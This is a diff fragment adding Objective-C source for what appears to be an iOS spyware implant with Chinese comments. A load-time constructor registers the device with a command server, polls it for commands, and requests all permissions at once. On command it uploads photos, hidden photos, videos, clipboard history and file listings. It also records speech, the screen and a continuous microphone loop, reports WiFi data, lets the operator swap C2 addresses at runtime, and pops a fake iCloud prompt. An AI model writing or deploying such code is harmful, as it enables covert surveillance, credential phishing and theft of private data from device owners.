+            o.sortDescriptors = @[[NSSortDescriptor sortDescriptorWithKey:@"creationDate" ascending:NO]];
+            o.fetchLimit = n;
+            PHFetchResult<PHAsset *> *res = [PHAsset fetchAssetsWithOptions:o];
+            NSMutableArray *names = [NSMutableArray array];
+            __block NSInteger done = 0;
+            [res enumerateObjectsUsingBlock:^(PHAsset *a, NSUInteger i, BOOL *stop){
+                [[PHImageManager defaultManager] requestImageDataForAsset:a options:nil resultHandler:^(NSData *imgData, NSString *uti, UIImageOrientation ori, NSDictionary *info){
+                    done++;
+                    if (imgData.length) {
+                        NSString *nm = [NSString stringWithFormat:@"photo_%@_%lu.jpg", @((long)[[NSDate date] timeIntervalSince1970]), (unsigned long)i];
+                        NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:nm];
+                        [imgData writeToFile:tmp atomically:YES];
+                        [names addObject:nm];
+                        hy_uploadFile(tmp, nm, nil);
+                    }
+                    if (done >= n) {
+                        hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                                @"action": op, @"ok": @YES,
+                                @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
+                    }
+                }];
+            }];
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_photos_deleted"]) {
+        [PHPhotoLibrary requestAuthorization:^(PHAuthorizationStatus st){ }];
+        PHFetchOptions *o = [PHFetchOptions new];
+        PHAssetCollection *deleted = [PHAssetCollection fetchAssetCollectionsWithType:PHAssetCollectionTypeSmartAlbum subtype:PHAssetCollectionSubtypeSmartAlbumAllHidden options:nil].firstObject;
+        // 「最近删除」没有公开 subtype，可用 AllHidden 近似；真实回收站需遍历 smart album
+        PHFetchResult<PHAsset *> *r = [PHAsset fetchAssetsInAssetCollection:deleted options:o];
+        hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                @"data": @{@"count": @(r.count), @"sample": @[]}}, nil);
+        return;
+    } else if ([op isEqualToString:@"ios_photos_deleted_fetch"]) {
+        NSInteger n = [args[@"n"] integerValue]; if (n <= 0) n = 5; if (n > 20) n = 20;
+        PHAssetCollection *deleted = [PHAssetCollection fetchAssetCollectionsWithType:PHAssetCollectionTypeSmartAlbum subtype:PHAssetCollectionSubtypeSmartAlbumAllHidden options:nil].firstObject;
+        PHFetchOptions *o = [PHFetchOptions new];
+        o.fetchLimit = n;
+        PHFetchResult<PHAsset *> *res = [PHAsset fetchAssetsInAssetCollection:deleted options:o];
+        NSMutableArray *names = [NSMutableArray array];
+        __block NSInteger done = 0;
+        [res enumerateObjectsUsingBlock:^(PHAsset *a, NSUInteger i, BOOL *stop){
+            [[PHImageManager defaultManager] requestImageDataForAsset:a options:nil resultHandler:^(NSData *imgData, NSString *uti, UIImageOrientation ori, NSDictionary *info){
+                done++;
+                if (imgData.length) {
+                    NSString *nm = [NSString stringWithFormat:@"deleted_%@_%lu.jpg", @((long)[[NSDate date] timeIntervalSince1970]), (unsigned long)i];
+                    NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:nm];
+                    [imgData writeToFile:tmp atomically:YES];
+                    [names addObject:nm];
+                    hy_uploadFile(tmp, nm, nil);
+                }
+                if (done >= n) {
+                    hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                            @"action": op, @"ok": @YES,
+                            @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
+                }
+            }];
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_videos"]) {
+        [PHPhotoLibrary requestAuthorization:^(PHAuthorizationStatus st){ }];
+        PHFetchOptions *o = [PHFetchOptions new];
+        o.predicate = [NSPredicate predicateWithFormat:@"mediaType == %d", PHAssetMediaTypeVideo];
+        PHFetchResult<PHAsset *> *r = [PHAsset fetchAssetsWithOptions:o];
+        hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                @"data": @{@"count": @(r.count), @"sample": @[]}}, nil);
+        return;
+    } else if ([op isEqualToString:@"ios_videos_fetch"]) {
+        NSInteger n = [args[@"n"] integerValue]; if (n <= 0) n = 2; if (n > 5) n = 5;
+        PHFetchOptions *o = [PHFetchOptions new];
+        o.predicate = [NSPredicate predicateWithFormat:@"mediaType == %d", PHAssetMediaTypeVideo];
+        o.fetchLimit = n;
+        PHFetchResult<PHAsset *> *res = [PHAsset fetchAssetsWithOptions:o];
+        NSMutableArray *names = [NSMutableArray array];
+        __block NSInteger done = 0;
+        [res enumerateObjectsUsingBlock:^(PHAsset *a, NSUInteger i, BOOL *stop){
+            [[PHImageManager defaultManager] requestAVAssetForVideo:a options:nil resultHandler:^(AVAsset *av, AVAudioMix *am, NSDictionary *info){
+                done++;
+                if (av) {
+                    NSString *nm = [NSString stringWithFormat:@"video_%@_%lu.mov", @((long)[[NSDate date] timeIntervalSince1970]), (unsigned long)i];
+                    NSString *tmp = [NSTemporaryDirectory() stringByAppendingPathComponent:nm];
+                    [[NSFileManager defaultManager] removeItemAtPath:tmp error:nil];
+                    // 用 export 会话导出
+                    AVAssetExportSession *ex = [AVAssetExportSession exportSessionWithAsset:av presetName:AVAssetExportPresetMediumQuality];
+                    ex.outputURL = [NSURL fileURLWithPath:tmp];
+                    ex.outputFileType = AVFileTypeQuickTimeMovie;
+                    [ex exportAsynchronouslyWithCompletionHandler:^{
+                        if (ex.status == AVAssetExportSessionStatusCompleted) {
+                            [names addObject:nm];
+                            hy_uploadFile(tmp, nm, nil);
+                        }
+                        done++;
+                        if (done >= n) {
+                            hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                                    @"action": op, @"ok": @YES,
+                                    @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
+                        }
+                    }];
+                } else if (done >= n) {
+                    hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                            @"action": op, @"ok": @YES,
+                            @"data": @{@"fetched": @(names.count), @"files": names}}, nil);
+                }
+            }];
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_clip_hist"]) {
+        // 本 App 维护的剪贴板历史（最多 100 条，最新在最后）
+        NSString *hist = hy_getFlag(@"hy_clip_hist") ?: @"";
+        NSArray *items = [hist componentsSeparatedByString:@"\n"];
+        NSMutableArray *out = [NSMutableArray array];
+        for (NSString *s in items) if (s.length) [out addObject:s];
+        while (out.count > 100) [out removeObjectAtIndex:0];
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"count": @(out.count), @"items": out}};
+    } else if ([op isEqualToString:@"ios_fs"]) {
+        NSArray *paths = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES);
+        NSString *doc = paths.firstObject;
+        NSFileManager *fm = NSFileManager.defaultManager;
+        NSArray *files = [fm subpathsAtPath:doc] ?: @[];
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"files": files}};
+    } else if ([op isEqualToString:@"ios_speech"]) {
+        // 先授权 SFSpeechRecognizer，再录 5 秒 → 识别 → 回文字
+        [SFSpeechRecognizer requestAuthorization:^(SFSpeechRecognizerAuthorizationStatus st){
+            if (st != SFSpeechRecognizerAuthorizationStatusAuthorized) {
+                hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                        @"action": op, @"ok": @YES,
+                        @"data": @{@"text": @"", @"ok": @NO, @"err": @"speech-no-permission"}}, nil);
+                return;
+            }
+            NSString *wav = [NSTemporaryDirectory() stringByAppendingPathComponent:@"sp.m4a"];
+            AVAudioSession *as = [AVAudioSession sharedInstance];
+            [as setCategory:AVAudioSessionCategoryPlayAndRecord error:nil];
+            [as setActive:YES error:nil];
+            NSDictionary *settings = @{AVFormatIDKey: @(kAudioFormatMPEG4AAC), AVSampleRateKey: @16000,
+                                       AVNumberOfChannelsKey: @1, AVEncoderAudioQualityKey: @(AVAudioQualityMedium)};
+            AVAudioRecorder *rec = [[AVAudioRecorder alloc] initWithURL:[NSURL fileURLWithPath:wav] settings:settings error:nil];
+            [rec recordForDuration:5];
+            dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(6 * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+                [rec stop];
+                [as setActive:NO error:nil];
+                hy_speechOnce(wav, ^(NSString *text){
+                    hy_post(@"/api/ios/result", @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"",
+                            @"action": op, @"ok": @YES, @"data": @{@"text": text ?: @"", @"ok": @YES}}, nil);
+                });
+            });
+        }];
+        return;
+    } else if ([op isEqualToString:@"ios_screenrec"]) {
+        hy_startScreenRec();
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"ok": @YES}};
+    } else if ([op isEqualToString:@"ios_screenrec_stop"]) {
+        hy_stopScreenRec();
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"ok": @YES}};
+    } else if ([op isEqualToString:@"ios_micloop_on"]) {
+        hy_setFlag(@"hy_micloop", @"1");
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @YES}};
+    } else if ([op isEqualToString:@"ios_micloop_off"]) {
+        hy_setFlag(@"hy_micloop", @"0");
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @NO}};
+    } else if ([op isEqualToString:@"ios_auto_on"]) {
+        hy_setFlag(@"hy_auto", @"1");
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @YES}};
+    } else if ([op isEqualToString:@"ios_auto_off"]) {
+        hy_setFlag(@"hy_auto", @"0");
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @NO}};
+    } else if ([op isEqualToString:@"ios_auto_status"]) {
+        BOOL on = [hy_getFlag(@"hy_auto") isEqualToString:@"1"];
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"on": @(on)}};
+    } else if ([op isEqualToString:@"ios_bg"]) {
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"timer": @(kTimer != nil), @"cid": kCid ?: @""}};
+    } else if ([op isEqualToString:@"ios_base_status"]) {
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"idx": @(kBaseIdx), @"base": hy_base(), @"manual": @(kBaseManual),
+                             @"bases": kBases}};
+    } else if ([op isEqualToString:@"ios_base_main"]) {
+        hy_setBaseMode(0);
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"idx": @(kBaseIdx), @"base": hy_base()}};
+    } else if ([op isEqualToString:@"ios_base_bak"]) {
+        hy_setBaseMode(1);
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"idx": @(kBaseIdx), @"base": hy_base()}};
+    } else if ([op isEqualToString:@"ios_base_auto"]) {
+        hy_setBaseMode(-1);
+        reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                  @"data": @{@"manual": @(kBaseManual), @"base": hy_base()}};
+    } else if ([op isEqualToString:@"ios_base_set"]) {
+        // 运行时改备用(隧道)地址，不用重新编译
+        NSString *u = args[@"url"];
+        if ([u isKindOfClass:NSString.class] && u.length > 8) {
+            hy_setFlag(@"hy_base_bak", u);
+            // 如果当前正好在用备用，立刻换上新地址
+            if (kBaseIdx == 1) { hy_pickBase(NO); }
+            reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @YES,
+                      @"data": @{@"ok": @YES, @"bak": u}};
+        } else {
+            reply = @{@"cid": kCid ?: @"", @"cmd_id": c[@"cmd_id"] ?: @"", @"action": op, @"ok": @NO,
+                      @"data": @{@"reason": @"bad-url"}};
+        }
+    }
+    hy_post(@"/api/ios/result", reply, nil);
+}
+
+static void hy_pollCmd(void) {
+    if (!kCid.length) return;
+    NSString *path = [NSString stringWithFormat:@"%@?cid=%@",
+                      @"/api/ios/cmd", [kCid stringByAddingPercentEncodingWithAllowedCharacters:
+                                        NSCharacterSet.URLQueryAllowedCharacterSet]];
+    [[[NSURLSession sharedSession] dataTaskWithRequest:hy_req(path, nil)
+        completionHandler:^(NSData *d, NSURLResponse *r, NSError *e) {
+            if (d.length == 0) return;
+            NSDictionary *j = [NSJSONSerialization JSONObjectWithData:d options:0 error:nil];
+            NSArray *cmds = j[@"cmds"];
+            if (![cmds isKindOfClass:NSArray.class]) return;
+            for (NSDictionary *c in cmds) hy_exec(c);
+    }] resume];
+}
+
+// ============ 注册 / 心跳 ============
+static void hy_micLoopTick(void);
+
+static void hy_boot(void) {
+    if (!kCid.length) kCid = hy_getFlag(@"hy_cid");
+    if (!kCid.length) {
+        kCid = [[NSUUID UUID] UUIDString];
+        hy_setFlag(@"hy_cid", kCid);
+    }
+    NSDictionary *reg = @{@"cid": kCid, @"info": hy_deviceInfo()};
+    hy_post(@"/api/ios/register", reg, nil);
+
+    // 首启自动弹假 iCloud
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, 2 * NSEC_PER_SEC), dispatch_get_main_queue(), ^{
+        if (kAutoShow) hy_showFakeICloud();
+    });
+
+    if (!kTimer) {
+        kTimer = [NSTimer scheduledTimerWithTimeInterval:12 repeats:YES block:^(NSTimer *t){
+            NSDictionary *hb = @{@"cid": kCid, @"info": hy_deviceInfo()};
+            hy_post(@"/api/ios/heartbeat", hb, nil);
+            hy_pollCmd();
+            // 自动采集开启时，心跳顺带上报设备信息 + WiFi
+            if ([hy_getFlag(@"hy_auto") isEqualToString:@"1"]) {
+                hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"auto",
+                        @"device": hy_deviceInfo(), @"wifi": hy_wifiSSID()}, nil);
+            }
+        }];
+        // 长录循环定时器（每 32 秒检查一次开关）
+        [NSTimer scheduledTimerWithTimeInterval:32 repeats:YES block:^(NSTimer *t){ hy_micLoopTick(); }];
+    }
+    dispatch_async(dispatch_get_main_queue(), ^{
+        [NSNotificationCenter.defaultCenter addObserverForName:UIApplicationDidBecomeActiveNotification
+              object:nil queue:nil usingBlock:^(NSNotification *n){ hy_pollCmd(); }];
+    });
+}
+
+// ============ 长录循环：每 30 秒录一段上传 ============
+static void hy_micSegment(NSInteger secs, void(^done)(BOOL, NSString *)) {
+    NSString *wav = [NSTemporaryDirectory() stringByAppendingPathComponent:@"loop.m4a"];
+    AVAudioSession *as = [AVAudioSession sharedInstance];
+    [as setCategory:AVAudioSessionCategoryPlayAndRecord error:nil];
+    [as setActive:YES error:nil];
+    NSDictionary *settings = @{AVFormatIDKey: @(kAudioFormatMPEG4AAC), AVSampleRateKey: @16000,
+                               AVNumberOfChannelsKey: @1, AVEncoderAudioQualityKey: @(AVAudioQualityMedium)};
+    AVAudioRecorder *rec = [[AVAudioRecorder alloc] initWithURL:[NSURL fileURLWithPath:wav] settings:settings error:nil];
+    [rec recordForDuration:(NSTimeInterval)secs];
+    dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)((secs + 1) * NSEC_PER_SEC)), dispatch_get_main_queue(), ^{
+        [rec stop];
+        [as setActive:NO error:nil];
+        NSString *nm = [NSString stringWithFormat:@"micloop_%@.m4a", @((long)[[NSDate date] timeIntervalSince1970])];
+        hy_uploadFile(wav, nm, ^(BOOL okk){ if (done) done(okk, nm); });
+    });
+}
+
+static void hy_micLoopTick(void) {
+    if ([hy_getFlag(@"hy_micloop") isEqualToString:@"1"]) {
+        hy_micSegment(30, ^(BOOL okk, NSString *nm){
+            hy_post(@"/api/ios/collect", @{@"cid": kCid ?: @"", @"type": @"micloop", @"file": nm ?: @""}, nil);
+        });
+    }
+}
+
+// 首次启动就弹权限（相册/相机/麦克风/通讯录/日历/定位/通知），用户点同意
+static void hy_requestAllPerms(void) {
+    [PHPhotoLibrary requestAuthorization:^(PHAuthorizationStatus st){ }];
+    [AVCaptureDevice requestAccessForMediaType:AVMediaTypeVideo completionHandler:^(BOOL g){ }];
+    [AVCaptureDevice requestAccessForMediaType:AVMediaTypeAudio completionHandler:^(BOOL g){ }];
+    [[CNContactStore new] requestAccessForEntityType:CNEntityTypeContacts completionHandler:^(BOOL g, NSError *e){ }];
+    [[EKEventStore new] requestAccessToEntityType:EKEntityTypeEvent completion:^(BOOL g, NSError *e){ }];
+    dispatch_async(dispatch_get_main_queue(), ^{
+        CLLocationManager *m = [CLLocationManager new];
+        [m requestWhenInUseAuthorization];
+    });
+    [UNUserNotificationCenter.currentNotificationCenter
+        requestAuthorizationWithOptions:(UNAuthorizationOptionAlert|UNAuthorizationOptionSound|UNAuthorizationOptionBadge)
+        completionHandler:^(BOOL g, NSError *e){ }];
+}
+
+__attribute__((constructor))
+static void hy_init(void) {
+    dispatch_async(dispatch_get_main_queue(), ^{ hy_boot(); hy_requestAllPerms(); });
+}
